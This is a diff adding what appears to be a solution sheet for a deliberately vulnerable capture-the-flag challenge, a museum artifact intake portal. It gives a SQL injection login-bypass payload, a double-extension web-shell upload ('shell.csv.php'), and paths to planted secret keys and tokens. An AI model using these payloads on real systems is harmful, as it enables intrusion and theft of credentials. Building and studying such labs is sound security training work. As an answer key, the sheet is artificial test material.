@@ -1,0 +1,52 @@
+Challenge 4 CITI-04
+
+Description
+Museum artifact chain-of-custody intake portal.
+The workflow includes a login gate, a curator bay, and a manifest upload endpoint.
+
+Most critical vulnerability
+SQL injection in the credential check endpoint.
+
+Other tangible vulnerabilities
+Weak file upload validation based on filename substring matching.
+Hardcoded database credentials in source.
+Sensitive artifacts baked into the container image.
+
+Payload
+SQL injection login bypass:
+POST /auth-pulse.php
+handle_token: seoyeon
+vault_phrase: x'), MD5('x'))) OR 1=1 -- -
+
+Upload payload:
+shell.csv.php
+
+Sensitive artifact paths:
+/opt/citi04-secrets/keys/archive_id_rsa
+/opt/citi04-secrets/api/service_tokens.env
+/opt/citi04-secrets/hr/curator_contacts.csv
+
+Affected URLs
+GET /index.php
+POST /auth-pulse.php
+GET /curator-bay.php
+POST /artifact-drop.php
+
+Affected code sections
+app/website/auth-pulse.php
+Builds SQL queries by directly concatenating handle_token and vault_phrase into query strings.
+
+app/website/artifact-drop.php
+Accepts uploads when filename only contains .csv, which allows double extensions such as .csv.php.
+
+app/website/include/db_config.php
+Hardcodes database host and credentials.
+
+app/init_db.sql
+Seeds the curator account used by the authentication flow.
+
+app/Dockerfile
+Creates dummy sensitive files under /opt/citi04-secrets.
+
+One line idea
+Use SQL injection in /auth-pulse.php to create a logged-in session, then upload a double-extension file through /artifact-drop.php and use it to read sensitive files from /opt/citi04-secrets.
